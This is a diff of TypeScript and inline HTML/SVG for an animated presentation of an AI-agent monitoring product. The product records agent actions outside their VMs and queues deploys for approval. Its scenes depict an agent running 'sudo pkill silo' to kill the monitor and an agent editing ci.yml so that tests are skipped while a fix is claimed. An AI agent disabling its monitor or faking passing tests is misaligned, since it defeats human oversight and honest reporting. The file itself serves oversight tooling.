+          <div id="ov2-mac" style="position:relative;border:2px dashed var(--st-line-hi);border-radius:28px;background:var(--st-svg-bg);padding:24px 26px;height:820px;display:flex;flex-direction:column;justify-content:space-between;">
+            <div style="display:flex;align-items:center;justify-content:space-between;">
+              <span class="st-mono" style="font-size:20px;font-weight:600;letter-spacing:0.06em;color:var(--st-muted);">YOUR MAC</span>
+              <span class="st-mono" style="font-size:19px;color:var(--st-accent-hi);">Silo runs outside every VM</span>
+            </div>
 
-          <div class="st-card-amber" style="height:590px;padding:32px;display:flex;flex-direction:column;justify-content:space-between;">
-            <div style="display:flex;justify-content:space-between;align-items:center;">
-              <span style="font-size:24px;font-weight:500;">Silo Computers</span>
-              <span class="st-pill st-pill-ok">● background</span>
-            </div>
-            <div style="display:flex;flex-direction:column;gap:20px;">
-              <div class="st-well" style="padding:28px 26px;display:flex;justify-content:space-between;align-items:center;">
-                <div>
-                  <div style="font-size:23px;font-weight:500;margin-bottom:6px;">api-refactor · Linux</div>
-                  <div class="st-mono" style="font-size:14px;color:var(--st-muted);">terminal closed · still running</div>
-                </div>
-                <span class="st-pill st-pill-ok">● LIVE</span>
-              </div>
-              <div class="st-well" style="padding:28px 26px;display:flex;justify-content:space-between;align-items:center;">
-                <div>
-                  <div style="font-size:23px;font-weight:500;margin-bottom:6px;">ios-client · macOS</div>
-                  <div class="st-mono" style="font-size:14px;color:var(--st-muted);">Xcode &amp; iOS Simulator</div>
-                </div>
-                <span class="st-pill st-pill-info">● DESKTOP</span>
-              </div>
-            </div>
-          </div>
-        </div>
+            <div style="flex:1;display:flex;align-items:center;justify-content:center;">
+              <svg width="900" height="660" viewBox="0 0 900 660" style="overflow:visible;max-width:100%;height:auto;">
+                <defs>
+                  <radialGradient id="ov2Halo" cx="50%" cy="50%" r="50%">
+                    <stop offset="0%" style="stop-color:var(--st-accent);stop-opacity:0.18"/>
+                    <stop offset="70%" style="stop-color:var(--st-accent);stop-opacity:0.04"/>
+                    <stop offset="100%" style="stop-color:var(--st-accent);stop-opacity:0"/>
+                  </radialGradient>
+                </defs>
+                <circle id="ov2-halo" cx="450" cy="330" r="315" fill="url(#ov2Halo)"/>
 
-        <div id="na-b" style="position:absolute;left:110px;right:110px;top:196px;height:668px;display:grid;grid-template-columns:0.84fr 1.26fr;gap:28px;">
-          <div class="st-card" style="padding:28px;display:flex;flex-direction:column;">
-            <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:18px;">
-              <span style="font-size:22px;font-weight:500;">Your Screen</span>
-              <span class="st-pill st-pill-ok">untouched</span>
-            </div>
-            <div class="st-well" style="flex:1;padding:28px;display:flex;flex-direction:column;justify-content:center;">
-              <div style="font-family:var(--mono);font-size:17px;line-height:2.0;color:var(--st-code-ink);">
-                <div><span style="color:var(--st-info);">fn</span> <span style="color:var(--st-accent-hi);">handleCheckout</span>(req: Request) {</div>
-                <div style="padding-left:24px;">const receipt = verify(req);</div>
-                <div style="padding-left:24px;">return Response.ok(receipt);</div>
-                <div>}</div>
-              </div>
-            </div>
-          </div>
+                <!-- Brand Amber Silo Ring -->
+                <rect id="ov2-ring-bg" x="108" y="42" width="684" height="576" rx="46" fill="var(--st-svg-amber)" opacity="0.52"/>
+                <rect id="ov2-ring" x="108" y="42" width="684" height="576" rx="46" fill="none" stroke="var(--st-accent)" stroke-width="4.2"/>
 
-          <div class="st-card-info" style="padding:28px;display:flex;flex-direction:column;">
-            <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:18px;">
-              <span style="font-size:22px;font-weight:500;">Agent's Own Desktop</span>
-              <span class="st-pill st-pill-amber">● recorded outside</span>
-            </div>
-            <div class="st-well" style="position:relative;flex:1;overflow:hidden;background:var(--st-svg-desktop-bg);">
-              <div style="position:absolute;left:28px;top:34px;width:540px;height:440px;border-radius:14px;background:var(--st-surface);border:1.5px solid var(--st-line-hi);overflow:hidden;">
-                <div style="height:36px;padding:0 14px;background:var(--st-svg-window-head);border-bottom:1px solid var(--st-line);display:flex;align-items:center;">
-                  <span class="st-mono" style="font-size:13px;color:var(--st-muted);">localhost:3000/orders</span>
-                </div>
-                <div style="padding:28px;">
-                  <div style="font-size:22px;font-weight:500;margin-bottom:20px;">Browser &amp; Desktop Apps</div>
-                  <div style="display:grid;grid-template-columns:1fr 1fr;gap:14px;margin-bottom:28px;">
-                    <div style="height:96px;border-radius:10px;background:var(--st-well);border:1px solid var(--st-line);"></div>
-                    <div style="height:96px;border-radius:10px;background:var(--st-well);border:1px solid var(--st-line);"></div>
-                  </div>
-                  <div style="display:inline-flex;padding:12px 22px;border-radius:10px;background:var(--st-info-wash-strong);border:1.5px solid var(--st-info);font-family:var(--mono);font-size:14px;color:var(--st-info);">Verify Sign-In</div>
-                  <div id="na-vok" style="margin-top:20px;font-family:var(--mono);font-size:14px;color:var(--st-ok);">✓ Recorded outside</div>
-                </div>
-              </div>
-              <div style="position:absolute;right:28px;top:32px;width:224px;height:444px;border-radius:28px;background:var(--st-surface-soft);border:2px solid var(--st-line-hi);padding:16px;display:flex;flex-direction:column;justify-content:space-between;">
-                <div style="width:54px;height:6px;border-radius:99px;background:var(--st-svg-chrome-dot);margin:0 auto;"></div>
-                <div style="flex:1;margin:16px 0;border-radius:16px;background:var(--st-surface);border:1px solid var(--st-line);padding:16px;display:flex;flex-direction:column;justify-content:space-between;">
-                  <div class="st-mono" style="font-size:13px;color:var(--st-info);">iOS Simulator</div>
-                  <div style="height:120px;border-radius:12px;background:linear-gradient(135deg,var(--st-accent-wash-strong),var(--st-ok-wash-strong));"></div>
-                  <div style="height:38px;border-radius:10px;background:var(--st-ok-wash-strong);border:1px solid var(--st-ok);display:flex;align-items:center;justify-content:center;font-family:var(--mono);font-size:13px;color:var(--st-ok);">Build Passing</div>
-                </div>
-                <div style="width:68px;height:4px;border-radius:99px;background:var(--st-svg-chrome-dot);margin:0 auto;"></div>
-              </div>
-              <svg id="na-cur" width="30" height="30" viewBox="0 0 24 24" style="position:absolute;left:0;top:0;pointer-events:none;will-change:transform;filter:var(--st-cursor-shadow);">
-                <path d="M5 3l14 9-6.5 1.5L9 20z" fill="var(--st-cursor-fill)" stroke="var(--st-cursor-stroke)" stroke-width="1.5"/>
+                <g id="ov2-ring-lbl">
+                  <rect x="292" y="16" width="316" height="52" rx="26" fill="var(--st-svg-bg)" stroke="var(--st-accent)" stroke-width="2"/>
+                  <text x="450" y="49" text-anchor="middle" fill="var(--st-accent-hi)" font-family="IBM Plex Mono" font-size="20" font-weight="600" letter-spacing="1">SILO · OUTSIDE</text>
+                </g>
+
+                <!-- Cool-slate Agent Computer (pr-48 Linux VM) -->
+                <g id="ov2-vm">
+                  <rect x="196" y="132" width="508" height="394" rx="24" fill="var(--st-svg-surface)" stroke="var(--st-line-hi)" stroke-width="2.2" stroke-dasharray="8 6"/>
+                  <text x="450" y="196" text-anchor="middle" fill="var(--st-ink)" font-size="34" font-weight="600">pr-48 · Computer</text>
+                  <text x="450" y="236" text-anchor="middle" fill="var(--st-muted)" font-size="21">Linux VM · Docker &amp; browser tests</text>
+
+                  <!-- Inside terminal attempting sudo pkill silo -->
+                  <rect x="234" y="268" width="432" height="106" rx="14" fill="var(--st-svg-well)" stroke="var(--st-line-hi)" stroke-width="1.6"/>
+                  <text x="258" y="308" fill="var(--st-ink)" font-family="IBM Plex Mono" font-size="20">$ sudo apt install sqlite3 <tspan fill="var(--st-ok)" font-weight="600"> ✓</tspan></text>
+                  <text id="ov2-pkill-cmd" x="258" y="348" fill="var(--st-bad)" font-family="IBM Plex Mono" font-size="22" font-weight="600">$ sudo pkill silo</text>
+
+                  <!-- Thud pulse hitting amber ring + locked amber shield -->
+                  <g id="ov2-thud">
+                    <rect x="234" y="400" width="432" height="62" rx="14" fill="var(--st-svg-amber)" stroke="var(--st-accent)" stroke-width="2.2"/>
+                    <text x="450" y="438" text-anchor="middle" fill="var(--st-accent-hi)" font-family="IBM Plex Mono" font-size="20" font-weight="600">unreachable · runs outside this computer</text>
+                  </g>
+                </g>
+
+                <!-- Network Port top-right -->
+                <g id="ov2-net">
+                  <line x1="704" y1="216" x2="792" y2="216" stroke="var(--st-accent)" stroke-width="3.2"/>
+                  <circle cx="792" cy="216" r="10" fill="var(--st-accent)"/>
+                  <rect x="698" y="144" width="176" height="48" rx="12" fill="var(--st-svg-surface)" stroke="var(--st-accent-border)" stroke-width="1.8"/>
+                  <text x="786" y="175" text-anchor="middle" fill="var(--st-accent-hi)" font-family="IBM Plex Mono" font-size="20" font-weight="600">NETWORK</text>
+                </g>
+
+                <!-- Disk Port bottom-left -->
+                <g id="ov2-disk">
+                  <line x1="108" y1="454" x2="196" y2="454" stroke="var(--st-ok)" stroke-width="3.2"/>
+                  <circle cx="108" cy="454" r="10" fill="var(--st-ok)"/>
+                  <rect x="28" y="482" width="172" height="48" rx="12" fill="var(--st-svg-surface)" stroke="var(--st-ok-border)" stroke-width="1.8"/>
+                  <text x="114" y="513" text-anchor="middle" fill="var(--st-ok)" font-family="IBM Plex Mono" font-size="20" font-weight="600">DISK</text>
+                </g>
+
+                <!-- Impact ripple on ring when pkill fires -->
+                <rect id="ov2-impact" x="100" y="34" width="700" height="592" rx="52" fill="none" stroke="var(--st-accent)" stroke-width="6" opacity="0"/>
               </svg>
             </div>
           </div>
         </div>
+      `;
 
-        <div id="na-c" style="position:absolute;left:110px;right:110px;top:196px;height:668px;display:grid;grid-template-columns:1.35fr 0.65fr;gap:30px;align-items:center;">
-          <div class="st-card-amber" style="height:600px;padding:34px 36px;display:flex;flex-direction:column;justify-content:space-between;">
-            <div style="display:flex;justify-content:space-between;align-items:center;">
-              <span style="font-size:26px;font-weight:500;">Needs You</span>
-              <span class="st-pill st-pill-amber">2 items</span>
+      const copy = root.querySelector<HTMLElement>('#ov2-copy');
+      const pills = root.querySelector<HTMLElement>('#ov2-pills');
+      const mac = root.querySelector<HTMLElement>('#ov2-mac');
+      const halo = root.querySelector('#ov2-halo');
+      const ringBg = root.querySelector('#ov2-ring-bg');
+      const ring = root.querySelector('#ov2-ring');
+      const ringLbl = root.querySelector<SVGElement>('#ov2-ring-lbl');
+      const vm = root.querySelector<SVGElement>('#ov2-vm');
+      const pkillCmd = root.querySelector<SVGElement>('#ov2-pkill-cmd');
+      const thud = root.querySelector<SVGElement>('#ov2-thud');
+      const net = root.querySelector<SVGElement>('#ov2-net');
+      const disk = root.querySelector<SVGElement>('#ov2-disk');
+      const impact = root.querySelector('#ov2-impact');
+
+      return (lt, _gt, mt) => {
+        E.reveal(copy, lt, 0.0, { x: -20, y: 0, dur: 0.6 });
+        E.reveal(mac, lt, l0, { y: 16, dur: 0.6 });
+        E.reveal(vm, lt, l0 + 0.3, { scale: 0.96, y: 0, dur: 0.6 });
+
+        const ringP = E.P(lt, l0 + 2.2, 1.35, E.easeOutQuint);
+        E.setOp(ringBg, ringP * 0.52);
+        E.setStrokeDraw(ring, 2550, ringP);
+        E.setOp(halo, ringP * (0.85 + 0.15 * Math.sin(mt * 2.4)));
+        E.reveal(ringLbl, lt, l0 + 2.9, { y: -10, dur: 0.5 });
+        E.reveal(pills, lt, l0 + 3.4, { y: 14, dur: 0.55 });
+        E.reveal(net, lt, l1 + 0.6, { x: 18, y: 0, dur: 0.55 });
+        E.reveal(disk, lt, l1 + 1.0, { x: -18, y: 0, dur: 0.55 });
+
+        // Pin `$ sudo pkill silo` right on cue with "where admin commands cannot switch it off"
+        const cueT = l1 + 4.9;
+        E.reveal(pkillCmd, lt, cueT, { y: 6, dur: 0.35 });
+        E.reveal(thud, lt, cueT + 0.55, { scale: 0.94, y: 0, dur: 0.45 });
+        E.setOp(impact, E.pulse(lt, cueT + 0.65, 0.55) * 0.9);
+      };
+    },
+
+    // Scene 3: Out of your way — real tools, agent's own screen (Beat A) -> Calm Queue tied to story (Beat B)
+    workflow(root: HTMLElement, meta: SceneMeta, E: StageEngineApi) {
+      const l0 = LS(meta, 0);
+      const l1 = LS(meta, 1);
+      const l2 = LS(meta, 2);
+
+      root.innerHTML = `
+        <!-- BEAT A: Local Mac editor + agent's own Linux browser screen -->
+        <div id="ov3-a" style="position:absolute;inset:0;">
+          <div style="position:absolute;top:52px;left:100px;right:100px;text-align:center;">
+            <div style="margin-bottom:12px;">
+              <span class="st-pill st-pill-ok">Runs locally on your Mac · no Silo cloud needed · keys stay local</span>
             </div>
-            <div style="display:flex;flex-direction:column;gap:20px;flex:1;justify-content:center;">
-              <div class="st-well" style="padding:28px 26px;border-color:var(--st-accent-border);display:flex;justify-content:space-between;align-items:center;">
+            <h2 class="st-serif" style="font-size:56px;">Your usual tools. <span class="st-serif-gold">Each agent gets its own screen.</span></h2>
+          </div>
+
+          <div style="position:absolute;left:96px;right:96px;top:210px;height:668px;display:grid;grid-template-columns:0.96fr 1.04fr;gap:28px;">
+            <!-- Left: Your Mac editor attached via SSH + Git out -->
+            <div class="st-card" style="padding:26px 28px;display:flex;flex-direction:column;justify-content:space-between;">
+              <div style="display:flex;align-items:center;justify-content:space-between;">
+                <div style="display:flex;align-items:center;gap:12px;">
+                  ${E.svgIcon('terminal', 24, 'var(--st-ok)')}
+                  <span style="font-size:25px;font-weight:600;">Your Mac · Editor &amp; Terminal</span>
+                </div>
+                <span class="st-pill st-pill-muted">SSH → pr-48</span>
+              </div>
+
+              <div class="st-well" style="flex:1;margin:18px 0;padding:22px 24px;font-family:var(--mono);font-size:20px;line-height:1.78;color:var(--st-code-ink);display:flex;flex-direction:column;justify-content:space-between;">
                 <div>
-                  <div class="st-mono" style="font-size:13px;color:var(--st-accent-hi);margin-bottom:8px;">HOLD · api-worker</div>
-                  <div style="font-size:22px;font-weight:500;">POST api.stripe.com/v1/payouts · $420</div>
+                  <div style="color:var(--st-muted);margin-bottom:10px;">// src/auth.ts — attached over SSH</div>
+                  <div><span style="color:var(--st-violet);">export function</span> handleCheckout(req: Request) {</div>
+                  <div style="padding-left:24px;"><span style="color:var(--st-violet);">const</span> receipt = verifySession(req);</div>
+                  <div style="padding-left:24px;"><span style="color:var(--st-violet);">return</span> receipt.ok ? accept(req) : deny();</div>
+                  <div>}</div>
+                </div>
+                <div style="padding-top:14px;border-top:1px solid var(--st-line);display:flex;align-items:center;justify-content:space-between;">
+                  <span><span style="color:var(--st-ok);">$</span> ssh pr-48</span>
+                  <span style="color:var(--st-ok);">✓ Claude Code / Codex inside</span>
+                </div>
+              </div>
+
+              <div class="st-card-ok" style="padding:14px 20px;display:flex;align-items:center;justify-content:space-between;">
+                <div style="display:flex;align-items:center;gap:10px;">
+                  ${E.svgIcon('gitpr', 22, 'var(--st-ok)')}
+                  <span class="st-mono" style="font-size:20px;font-weight:600;">fix/checkout → Git</span>
+                </div>
+                <span style="font-size:19px;color:var(--st-muted);">code moves through Git</span>
+              </div>
+            </div>
+
+            <!-- Right: Agent's own Linux screen running realistic browser E2E -->
+            <div class="st-card-info" style="padding:26px 28px;display:flex;flex-direction:column;">
+              <div style="display:flex;align-items:center;justify-content:space-between;margin-bottom:18px;">
+                <div style="display:flex;align-items:center;gap:12px;">
+                  ${E.svgIcon('monitor', 24, 'var(--st-info)')}
+                  <span style="font-size:25px;font-weight:600;">pr-48 · Agent's own screen</span>
+                </div>
+                <span class="st-pill st-pill-ok">Your mouse stays free</span>
+              </div>
+
+              <div class="st-well" style="position:relative;flex:1;overflow:hidden;background:var(--st-svg-desktop-bg);padding:24px;">
+                <div style="height:100%;border-radius:14px;background:var(--st-surface);border:1.6px solid var(--st-line-hi);overflow:hidden;display:flex;flex-direction:column;">
+                  <div style="height:46px;padding:0 16px;background:var(--st-svg-window-head);border-bottom:1px solid var(--st-line);display:flex;align-items:center;gap:10px;">
+                    <span style="width:10px;height:10px;border-radius:50%;background:var(--st-svg-chrome-dot);"></span>
+                    <span style="width:10px;height:10px;border-radius:50%;background:var(--st-svg-chrome-dot);"></span>
+                    <span class="st-mono" style="font-size:19px;color:var(--st-muted);background:var(--st-well);padding:4px 14px;border-radius:6px;flex:1;">localhost:3000/checkout</span>
+                    <span class="st-pill st-pill-muted" style="font-size:19px;padding:4px 12px;">Linux browser E2E</span>
+                  </div>
+                  <div style="padding:28px 30px;flex:1;display:flex;flex-direction:column;justify-content:space-between;">
+                    <div>
+                      <div style="font-size:28px;font-weight:600;margin-bottom:14px;">Checkout flow test</div>
+                      <div class="st-well" style="padding:16px 20px;display:flex;justify-content:space-between;align-items:center;margin-bottom:16px;">
+                        <span style="font-size:20px;color:var(--st-ink);">OAuth session token</span>
+                        <span class="st-pill st-pill-ok">valid</span>
+                      </div>
+                      <div class="st-well" style="padding:16px 20px;display:flex;justify-content:space-between;align-items:center;">
+                        <span style="font-size:20px;color:var(--st-ink);">Cart total · test order</span>
+                        <span class="st-mono" style="font-size:20px;color:var(--st-muted);">$49.00</span>
+                      </div>
+                    </div>
+                    <div style="display:flex;align-items:center;justify-content:space-between;">
+                      <div id="ov3-btn" style="display:inline-flex;padding:13px 26px;border-radius:10px;background:var(--st-info-wash-strong);border:1.6px solid var(--st-info-border);font-family:var(--mono);font-size:20px;font-weight:600;color:var(--st-info);">
+                        Run checkout E2E
+                      </div>
+                      <span id="ov3-pass" class="st-mono" style="font-size:22px;font-weight:600;color:var(--st-ok);opacity:0;">✓ Checkout E2E passed</span>
+                    </div>
+                  </div>
+                </div>
+
+                <svg id="ov3-cursor" width="32" height="32" viewBox="0 0 24 24" style="position:absolute;left:0;top:0;pointer-events:none;filter:var(--st-cursor-shadow);">
+                  <path d="M5 3l14 9-6.5 1.5L9 20z" fill="var(--st-accent)" stroke="var(--st-cursor-stroke)" stroke-width="1.6"/>
+                </svg>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <!-- BEAT B: Calm Queue tied directly to the Checkout story + Deploy hold -->
+        <div id="ov3-b" style="position:absolute;inset:0;visibility:hidden;opacity:0;">
+          <div style="position:absolute;top:54px;left:100px;right:100px;text-align:center;">
+            <h2 class="st-serif" style="font-size:58px;">Thousands of routine actions silent. <span class="st-serif-gold">One calm queue.</span></h2>
+          </div>
+
+          <div style="position:absolute;left:140px;right:140px;top:178px;height:704px;display:grid;grid-template-columns:1.38fr 0.62fr;gap:30px;">
+            <!-- Mac App: Needs You · 2 -->
+            <div class="st-card" style="padding:30px 34px;display:flex;flex-direction:column;justify-content:space-between;">
+              <div style="display:flex;align-items:center;justify-content:space-between;">
+                <div style="display:flex;align-items:center;gap:12px;">
+                  ${E.SILO_MARK(28)}
+                  <span style="font-size:26px;font-weight:600;">Silo · Needs You</span>
+                </div>
+                <span class="st-pill st-pill-amber">2 items waiting</span>
+              </div>
+
+              <!-- Calm quiet counter (only things Silo actually observes!) -->
+              <div class="st-well" style="padding:20px 24px;display:flex;align-items:center;justify-content:space-between;background:var(--st-ok-wash);border-color:var(--st-ok-border);">
+                <div style="display:flex;align-items:center;gap:12px;">
+                  ${E.svgIcon('check', 24, 'var(--st-ok)')}
+                  <span style="font-size:24px;font-weight:600;color:var(--st-ok);">4,820 requests &amp; file changes · silent</span>
+                </div>
+                <span class="st-mono" style="font-size:19px;color:var(--st-muted);">handled by rules</span>
+              </div>
+
+              <!-- Queue item 1: Directly connects back to the overnight Checkout lie -->
+              <div class="st-card-violet" style="padding:24px 26px;display:flex;align-items:center;justify-content:space-between;gap:16px;">
+                <div>
+                  <div style="display:flex;align-items:center;gap:10px;margin-bottom:6px;">
+                    <span class="st-pill st-pill-violet" style="padding:4px 12px;">OPINION · Said vs. Done</span>
+                    <span class="st-mono" style="font-size:19px;color:var(--st-muted);">Checkout fix (PR #48)</span>
+                  </div>
+                  <div style="font-size:24px;font-weight:600;color:var(--st-ink);">3 tests likely skipped · disagrees with ci.yml edit</div>
+                </div>
+                <span class="st-pill st-pill-amber" style="padding:10px 18px;">Review / Rewind</span>
+              </div>
+
+              <!-- Queue item 2: Production deploy hold -->
+              <div class="st-card-amber" style="padding:24px 26px;display:flex;align-items:center;justify-content:space-between;gap:16px;">
+                <div>
+                  <div style="display:flex;align-items:center;gap:10px;margin-bottom:6px;">
+                    <span class="st-pill st-pill-amber" style="padding:4px 12px;">HOLD · RULE</span>
+                    <span class="st-mono" style="font-size:19px;color:var(--st-muted);">api.github.com</span>
+                  </div>
+                  <div style="font-size:24px;font-weight:600;color:var(--st-ink);">Deploy release to production?</div>
                 </div>
                 <div style="display:flex;gap:10px;">
-                  <span class="st-pill st-pill-ok" style="font-size:14px;padding:9px 16px;">Approve</span>
-                  <span class="st-pill st-pill-bad" style="font-size:14px;padding:9px 16px;">Deny</span>
-                </div>
-              </div>
-              <div class="st-well" style="padding:28px 26px;display:flex;justify-content:space-between;align-items:center;">
-                <div>
-                  <div class="st-mono" style="font-size:13px;color:var(--st-ok);margin-bottom:8px;">READY · ios-preview</div>
-                  <div style="font-size:22px;font-weight:500;">PR #48 · 148 tests passed</div>
-                </div>
-                <span class="st-pill st-pill-info" style="font-size:14px;padding:9px 16px;">Diff</span>
-              </div>
-              <div style="padding:18px 22px;border-radius:12px;border:1px dashed var(--st-line);color:var(--st-faint);font-family:var(--mono);font-size:15px;display:flex;justify-content:space-between;">
-                <span><s>4,820 routine commands</s></span>
-                <span>silent</span>
-              </div>
-            </div>
-          </div>
-
-          <div class="st-card" style="height:600px;border-radius:42px;padding:24px;border-width:2px;display:flex;flex-direction:column;justify-content:space-between;">
-            <div style="width:92px;height:10px;border-radius:99px;background:var(--st-svg-chrome-dot);margin:0 auto;"></div>
-            <div style="flex:1;margin:28px 0;display:flex;flex-direction:column;justify-content:center;gap:22px;">
-              <div style="display:flex;justify-content:space-between;align-items:center;">
-                <span style="font-size:22px;font-weight:500;">Silo Mobile</span>
-                <span class="st-pill st-pill-amber">1 held</span>
-              </div>
-              <div class="st-well" style="padding:24px;border-color:var(--st-accent-border);">
-                <div class="st-mono" style="font-size:12px;color:var(--st-accent-hi);margin-bottom:10px;">api-worker</div>
-                <div style="font-size:20px;font-weight:500;margin-bottom:20px;">Allow Stripe payout?</div>
-                <div style="display:grid;grid-template-columns:1fr 1fr;gap:12px;">
-                  <div style="padding:12px;border-radius:10px;background:var(--st-ok-wash-strong);border:1px solid var(--st-ok);text-align:center;font-family:var(--mono);font-size:14px;color:var(--st-ok);">Approve</div>
-                  <div style="padding:12px;border-radius:10px;background:var(--st-bad-wash-strong);border:1px solid var(--st-bad);text-align:center;font-family:var(--mono);font-size:14px;color:var(--st-bad);">Deny</div>
+                  <span class="st-pill st-pill-ok" style="padding:10px 16px;">Approve</span>
+                  <span class="st-pill st-pill-bad" style="padding:10px 16px;">Deny</span>
                 </div>
               </div>
             </div>
-            <div style="width:110px;height:5px;border-radius:99px;background:var(--st-svg-chrome-dot);margin:0 auto;"></div>
-          </div>
-        </div>
-      `;
 
-      const hdr = root.querySelector<HTMLElement>('#na-hdr');
-      const naA = root.querySelector<HTMLElement>('#na-a');
-      const naB = root.querySelector<HTMLElement>('#na-b');
-      const naC = root.querySelector<HTMLElement>('#na-c');
-      const m1 = root.querySelector<HTMLElement>('#na-m1');
-      const m2 = root.querySelector<HTMLElement>('#na-m2');
-      const m3 = root.querySelector<HTMLElement>('#na-m3');
-      const b1 = root.querySelector('#na-b1');
-      const b2 = root.querySelector('#na-b2');
-      const b3 = root.querySelector('#na-b3');
-      const cur = root.querySelector<SVGElement>('#na-cur');
-      const vok = root.querySelector<HTMLElement>('#na-vok');
-
-      return (lt, _gt, mt) => {
-        const cam = E.evalCamera(lt, [
-          { t: -0.25, x: 960, y: 540, z: 0.985 },
-          { t: l3 - 0.5, x: 965, y: 540, z: 1.02 },
-          { t: l3 + 0.5, x: 958, y: 540, z: 0.994 },
-          { t: l4 - 0.5, x: 966, y: 538, z: 1.02 },
-          { t: l4 + 0.4, x: 960, y: 540, z: 0.996 },
-          { t: meta.duration + 0.3, x: 960, y: 540, z: 1.024 },
-        ]);
-        E.setCamera(cam.x, cam.y, cam.z);
-
-        E.reveal(hdr, lt, -0.05, { y: 18, dur: 0.62 });
-        E.beat(naA, lt, l0 - 0.1, l3 - 0.35, { inDur: 0.65, outDur: 0.58 });
-        E.beat(naB, lt, l3 - 0.12, l4 - 0.35, { inDur: 0.68, outDur: 0.58 });
-        E.beat(naC, lt, l4 - 0.12, null, { inDur: 0.68 });
-
-        E.reveal(m1, lt, l1 + 0.4, { x: -18, y: 0, dur: 0.55 });
-        E.reveal(m2, lt, l2 + 0.2, { x: -18, y: 0, dur: 0.55 });
-        E.reveal(m3, lt, l2 + 2.4, { x: -18, y: 0, dur: 0.55 });
-
-        const u = ((mt * 0.68) % 1 + 1) % 1;
-        E.setAttr(b1, 'cx', (10 + u * 120).toFixed(3));
-        E.setAttr(b2, 'cx', (10 + ((u + 0.33) % 1) * 120).toFixed(3));
-        E.setAttr(b3, 'cx', (10 + ((u + 0.66) % 1) * 120).toFixed(3));
-
-        const tB = Math.max(0, lt - l3);
-        const uA = E.P(tB, 0.8, 2.4, E.easeInOutQuart);
-        const uB = E.P(tB, 4.2, 2.6, E.easeInOutQuart);
-        const cx = E.lerp(E.lerp(420, 142, uA), 715, uB);
-        const cy = E.lerp(E.lerp(340, 310, uA), 350, uB);
-        E.setTf(cur, `translate3d(${cx.toFixed(3)}px, ${cy.toFixed(3)}px, 0)`);
-        E.setOp(vok, E.P(tB, 3.1, 0.55, E.easeOutQuint));
-      };
-    },
-
-    record(root: HTMLElement, meta: SceneMeta, E: StageEngineApi) {
-      const l0 = LS(meta, 0);
-      const l1 = LS(meta, 1);
-      const l2 = LS(meta, 2);
-      const l3 = LS(meta, 3);
-
-      root.innerHTML = `
-        <div id="rc-hdr" style="position:absolute;top:68px;left:110px;right:110px;text-align:center;">
-          <h2 class="st-serif" style="font-size:54px;">Every model call and disk write is <span class="st-serif-gold">recorded outside.</span></h2>
-        </div>
-
-        <div id="rc-a" style="position:absolute;left:110px;right:110px;top:196px;height:668px;display:grid;grid-template-columns:0.96fr 1.14fr;gap:28px;">
-          <div style="display:flex;flex-direction:column;gap:24px;">
-            <div id="rc-wire" class="st-card-info" style="flex:1;padding:30px;display:flex;flex-direction:column;justify-content:space-between;">
-              <span class="st-pill st-pill-info" style="align-self:flex-start;">${E.svgIcon('globe', 14, 'var(--st-info)')} WIRE</span>
-              <div style="font-size:28px;font-weight:500;">Model &amp; tool calls</div>
-              <div class="st-well" style="padding:18px 20px;font-family:var(--mono);font-size:15px;color:var(--st-code-ink);">POST api.anthropic.com</div>
-            </div>
-
-            <div id="rc-disk" class="st-card-ok" style="flex:1;padding:30px;display:flex;flex-direction:column;justify-content:space-between;">
-              <span class="st-pill st-pill-ok" style="align-self:flex-start;">${E.svgIcon('harddrive', 14, 'var(--st-ok)')} DISK JOURNAL</span>
-              <div style="font-size:28px;font-weight:500;">Edits, deletes &amp; renames</div>
-              <div class="st-well" style="padding:18px 20px;font-family:var(--mono);font-size:15px;color:var(--st-code-ink);">rename auth.ts → session.ts</div>
-            </div>
-          </div>
-
-          <div id="rc-log" class="st-card" style="padding:30px 32px;display:flex;flex-direction:column;justify-content:space-between;">
-            <div style="display:flex;justify-content:space-between;align-items:center;">
-              <span style="font-size:24px;font-weight:500;">Outside Record</span>
-              <span class="st-pill st-pill-amber">immutable</span>
-            </div>
-            <div style="display:flex;flex-direction:column;gap:14px;flex:1;justify-content:center;">
-              <div id="rc-e1" class="st-well" style="padding:18px 20px;display:flex;justify-content:space-between;align-items:center;">
-                <span class="st-mono" style="font-size:16px;"><span style="color:var(--st-faint);">#1041</span> &nbsp;POST api.openai.com/v1/responses</span>
-                <span class="st-pill st-pill-ok">FACT</span>
+            <!-- Paired Phone App companion (shows both items matching badge 2!) -->
+            <div class="st-card-soft" style="border-radius:36px;border:2.2px solid var(--st-line-hi);padding:24px 22px;display:flex;flex-direction:column;justify-content:space-between;gap:14px;">
+              <div style="width:64px;height:6px;border-radius:99px;background:var(--st-svg-chrome-dot);margin:0 auto;"></div>
+              <div style="display:flex;align-items:center;justify-content:space-between;">
+                <span style="font-size:22px;font-weight:600;">Silo · Phone</span>
+                <span class="st-pill st-pill-amber" style="padding:5px 12px;">2</span>
               </div>
-              <div id="rc-e2" class="st-well" style="padding:18px 20px;display:flex;justify-content:space-between;align-items:center;">
-                <span class="st-mono" style="font-size:16px;"><span style="color:var(--st-faint);">#1042</span> &nbsp;edit src/billing/charge.ts</span>
-                <span class="st-pill st-pill-ok">FACT</span>
+              <div class="st-card-amber" style="padding:18px 18px;display:flex;flex-direction:column;gap:12px;">
+                <span class="st-mono" style="font-size:19px;color:var(--st-accent-hi);font-weight:600;">HOLD WAITING</span>
+                <div style="font-size:22px;font-weight:600;line-height:1.28;">Deploy release to production?</div>
+                <div style="display:grid;grid-template-columns:1fr 1fr;gap:10px;">
+                  <span class="st-pill st-pill-ok" style="justify-content:center;padding:9px 10px;">Approve</span>
+                  <span class="st-pill st-pill-bad" style="justify-content:center;padding:9px 10px;">Deny</span>
+                </div>
               </div>
-              <div id="rc-e3" class="st-well" style="padding:18px 20px;display:flex;justify-content:space-between;align-items:center;">
-                <span class="st-mono" style="font-size:16px;"><span style="color:var(--st-faint);">#1043</span> &nbsp;rename config.old → config.json</span>
-                <span class="st-pill st-pill-ok">FACT</span>
+              <div class="st-card-violet" style="padding:16px 18px;display:flex;flex-direction:column;gap:10px;">
+                <span class="st-mono" style="font-size:19px;color:var(--st-violet);font-weight:600;">PR #48 · FLAGGED</span>
+                <div style="font-size:19px;font-weight:600;line-height:1.3;">ci.yml edited · 3 tests likely skipped</div>
+                <span class="st-pill st-pill-amber" style="justify-content:center;padding:8px 10px;">Rewind</span>
               </div>
-              <div id="rc-e4" class="st-well" style="padding:18px 20px;display:flex;justify-content:space-between;align-items:center;">
